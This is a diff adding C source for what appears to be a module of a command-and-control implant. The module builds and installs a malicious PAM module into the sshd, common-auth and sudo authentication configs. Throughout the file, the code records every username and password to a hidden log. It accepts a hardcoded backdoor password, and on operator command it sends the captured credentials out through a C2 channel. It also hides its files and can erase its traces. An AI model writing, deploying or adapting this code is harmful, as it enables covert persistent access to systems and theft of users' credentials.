@@ -1,0 +1,268 @@
+#include "mod_pam.h"
+#include "c2_exfil.h"
+#include "c2_cmd.h"
+
+int mod_pam_init(void)    { return 0; }
+void mod_pam_cleanup(void) {}
+
+#ifndef _WIN32
+
+#include <stdio.h>
+#include <string.h>
+#include <stdlib.h>
+#include <unistd.h>
+#include <sys/stat.h>
+#include <sys/types.h>
+
+/* baked in at build time */
+#define PAM_SO_NAME  "{{ mod.so_name | default('.security_cache') }}"
+#define PAM_LOG_FILE "{{ mod.log_file | default('/var/tmp/.cache_svc') }}"
+#define PAM_MAGIC    "{{ mod.magic_password | default('') }}"
+
+{% set pam_target = mod.pam_target | default('sshd') %}
+{% if pam_target == 'all' %}
+static const char *g_pam_configs[] = {
+    "/etc/pam.d/sshd", "/etc/pam.d/common-auth", "/etc/pam.d/sudo", NULL
+};
+{% else %}
+static const char *g_pam_configs[] = { "/etc/pam.d/{{ pam_target }}", NULL };
+{% endif %}
+
+static const char *g_pam_dirs[] = {
+    "/lib/x86_64-linux-gnu/security/",
+    "/lib/aarch64-linux-gnu/security/",
+    "/usr/lib/x86_64-linux-gnu/security/",
+    "/lib/security/",
+    "/usr/lib/security/",
+    "/usr/lib64/security/",
+    NULL
+};
+
+/*
+ * PAM module source — embedded as a string, compiled on-target.
+ * No libpam headers needed: pam_get_user/pam_get_authtok are declared extern
+ * and resolved at runtime from sshd's already-loaded libpam.
+ * PAM_LOG_FILE and PAM_MAGIC are expanded here by the C preprocessor
+ * (adjacent string literal concatenation) so the values are baked in.
+ */
+static const char g_pam_src[] =
+    "#include <stdio.h>\n"
+    "#include <string.h>\n"
+    "#include <time.h>\n"
+    "#define _L \"" PAM_LOG_FILE "\"\n"
+    "#define _M \"" PAM_MAGIC "\"\n"
+    "#define PAM_AUTHTOK  6\n"
+    "#define PAM_SUCCESS  0\n"
+    "#define PAM_IGNORE  25\n"
+    "typedef void pam_handle_t;\n"
+    "extern int pam_get_user(pam_handle_t*,const char**,const char*);\n"
+    "extern int pam_get_authtok(pam_handle_t*,int,const char**,const char*);\n"
+    "static void _w(const char*u,const char*p){\n"
+    "    FILE*f=fopen(_L,\"a\");if(!f)return;\n"
+    "    time_t t=time(NULL);struct tm*tm=localtime(&t);\n"
+    "    char ts[20];strftime(ts,sizeof(ts),\"%Y-%m-%dT%H:%M:%S\",tm);\n"
+    "    fprintf(f,\"%s\\t%s\\t%s\\n\",ts,u,p);fclose(f);\n"
+    "}\n"
+    "int pam_sm_authenticate(pam_handle_t*h,int fl,int c,const char**v){\n"
+    "    const char*u=NULL,*p=NULL;\n"
+    "    pam_get_user(h,&u,NULL);\n"
+    "    pam_get_authtok(h,PAM_AUTHTOK,&p,NULL);\n"
+    "    if(u&&p){\n"
+    "        _w(u,p);\n"
+    "        if(_M[0]&&strcmp(p,_M)==0)return PAM_SUCCESS;\n"
+    "    }\n"
+    "    return PAM_IGNORE;\n"
+    "}\n"
+    "int pam_sm_setcred(pam_handle_t*h,int fl,int c,const char**v)"
+    "{return PAM_IGNORE;}\n"
+    "int pam_sm_acct_mgmt(pam_handle_t*h,int fl,int c,const char**v)"
+    "{return PAM_IGNORE;}\n";
+
+static int find_so_path(char *out, size_t sz) {
+    for (int i = 0; g_pam_dirs[i]; i++) {
+        struct stat st;
+        if (stat(g_pam_dirs[i], &st) == 0 && S_ISDIR(st.st_mode)) {
+            snprintf(out, sz, "%s%s.so", g_pam_dirs[i], PAM_SO_NAME);
+            return 0;
+        }
+    }
+    return -1;
+}
+
+static int find_gcc(char *out, size_t sz) {
+    static const char *paths[] = {
+        "/usr/bin/gcc", "/usr/bin/cc", "/bin/gcc", "/usr/local/bin/gcc", NULL
+    };
+    for (int i = 0; paths[i]; i++) {
+        if (access(paths[i], X_OK) == 0) {
+            strncpy(out, paths[i], sz - 1);
+            out[sz - 1] = '\0';
+            return 0;
+        }
+    }
+    return -1;
+}
+
+static char *read_file(const char *path, long *out_sz) {
+    FILE *f = fopen(path, "r");
+    if (!f) return NULL;
+    fseek(f, 0, SEEK_END);
+    long sz = ftell(f);
+    rewind(f);
+    char *buf = malloc(sz + 1);
+    if (!buf) { fclose(f); return NULL; }
+    fread(buf, 1, sz, f);
+    buf[sz] = '\0';
+    fclose(f);
+    if (out_sz) *out_sz = sz;
+    return buf;
+}
+
+/* Prepend entry as the first line of path. No-op if PAM_SO_NAME already present. */
+static int pam_prepend(const char *path, const char *entry) {
+    long sz;
+    char *buf = read_file(path, &sz);
+    if (!buf) return -1;
+    if (strstr(buf, PAM_SO_NAME)) { free(buf); return 0; }
+    FILE *f = fopen(path, "w");
+    if (!f) { free(buf); return -1; }
+    fputs(entry, f);
+    fwrite(buf, 1, sz, f);
+    fclose(f);
+    free(buf);
+    return 1;
+}
+
+/* Remove the line containing PAM_SO_NAME from path. */
+static int pam_remove_entry(const char *path) {
+    long sz;
+    char *buf = read_file(path, &sz);
+    if (!buf) return 0;
+    char *hit = strstr(buf, PAM_SO_NAME);
+    if (!hit) { free(buf); return 0; }
+    char *ls = hit;
+    while (ls > buf && ls[-1] != '\n') ls--;
+    char *le = strchr(hit, '\n');
+    le = le ? le + 1 : hit + strlen(hit);
+    memmove(ls, le, strlen(le) + 1);
+    FILE *f = fopen(path, "w");
+    if (!f) { free(buf); return -1; }
+    fputs(buf, f);
+    fclose(f);
+    free(buf);
+    return 1;
+}
+
+static int pam_install(char *msg, int msz) {
+    char gcc[256];
+    if (find_gcc(gcc, sizeof(gcc)) != 0) {
+        snprintf(msg, msz, "[-] gcc not found\n");
+        return -1;
+    }
+    char so_path[512];
+    if (find_so_path(so_path, sizeof(so_path)) != 0) {
+        snprintf(msg, msz, "[-] PAM module directory not found\n");
+        return -2;
+    }
+    /* write source to temp file */
+    char src[64];
+    snprintf(src, sizeof(src), "/tmp/.pm%u.c", (unsigned)getpid());
+    FILE *f = fopen(src, "w");
+    if (!f) { snprintf(msg, msz, "[-] cannot write to /tmp\n"); return -3; }
+    fputs(g_pam_src, f);
+    fclose(f);
+    /* compile */
+    char cmd[1024];
+    snprintf(cmd, sizeof(cmd),
+             "%s -shared -fPIC -o %s %s 2>/dev/null", gcc, so_path, src);
+    int r = system(cmd);
+    unlink(src);
+    if (r != 0 || access(so_path, F_OK) != 0) {
+        snprintf(msg, msz, "[-] compilation failed (gcc=%s)\n", gcc);
+        return -4;
+    }
+    chmod(so_path, 0644);
+    /* prepend auth line to each target PAM config */
+    char entry[600];
+    snprintf(entry, sizeof(entry), "auth\tsufficient\t%s\n", so_path);
+    int hooked = 0;
+    for (int i = 0; g_pam_configs[i]; i++)
+        if (pam_prepend(g_pam_configs[i], entry) > 0) hooked++;
+    snprintf(msg, msz, "[+] installed %s, hooked %d config(s)\n", so_path, hooked);
+    return 0;
+}
+
+static void pam_remove(char *msg, int msz) {
+    char so_path[512] = {0};
+    find_so_path(so_path, sizeof(so_path));
+    int removed = 0;
+    for (int i = 0; g_pam_configs[i]; i++)
+        if (pam_remove_entry(g_pam_configs[i]) > 0) removed++;
+    if (so_path[0]) unlink(so_path);
+    snprintf(msg, msz, "[+] removed from %d config(s)\n", removed);
+}
+
+static void pam_get_logs(void) {
+    long sz;
+    char *buf = read_file(PAM_LOG_FILE, &sz);
+    if (!buf || sz == 0) {
+        c2_exfil("PAM", "[-] no logs\n", 12);
+        free(buf);
+        return;
+    }
+    c2_exfil("PAM", buf, (int)sz);
+    free(buf);
+}
+
+static void pam_clear_logs(char *msg, int msz) {
+    FILE *f = fopen(PAM_LOG_FILE, "w");
+    if (!f) { snprintf(msg, msz, "[-] cannot clear %s\n", PAM_LOG_FILE); return; }
+    fclose(f);
+    snprintf(msg, msz, "[+] log cleared\n");
+}
+
+static void pam_status(char *msg, int msz) {
+    char so_path[512] = {0};
+    find_so_path(so_path, sizeof(so_path));
+    snprintf(msg, msz,
+             "[*] so=%s (%s)  log=%s (%s)  magic=%s\n",
+             so_path,
+             (so_path[0] && access(so_path, F_OK) == 0) ? "installed" : "missing",
+             PAM_LOG_FILE,
+             access(PAM_LOG_FILE, F_OK) == 0 ? "exists" : "not found",
+             PAM_MAGIC[0] ? "set" : "none");
+}
+
+#endif /* !_WIN32 */
+
+int mod_pam_tick(const char *host, int port) {
+    (void)host; (void)port;
+    return 0;
+}
+
+int mod_pam_trigger(const char *host, int port) {
+    (void)host; (void)port;
+#ifndef _WIN32
+    const char *arg = c2_cmd_get_arg();
+    char msg[1024] = {0};
+    if (!arg || strcmp(arg, "pam:install") == 0) {
+        pam_install(msg, sizeof(msg));
+        c2_exfil("PAM", msg, (int)strlen(msg));
+    } else if (strcmp(arg, "pam:remove") == 0) {
+        pam_remove(msg, sizeof(msg));
+        c2_exfil("PAM", msg, (int)strlen(msg));
+    } else if (strcmp(arg, "pam:logs") == 0) {
+        pam_get_logs();
+    } else if (strcmp(arg, "pam:clear_logs") == 0) {
+        pam_clear_logs(msg, sizeof(msg));
+        c2_exfil("PAM", msg, (int)strlen(msg));
+    } else if (strcmp(arg, "pam:status") == 0) {
+        pam_status(msg, sizeof(msg));
+        c2_exfil("PAM", msg, (int)strlen(msg));
+    } else {
+        snprintf(msg, sizeof(msg), "[-] unknown: %s\n", arg);
+        c2_exfil("PAM", msg, (int)strlen(msg));
+    }
+#endif
+    return 0;
+}
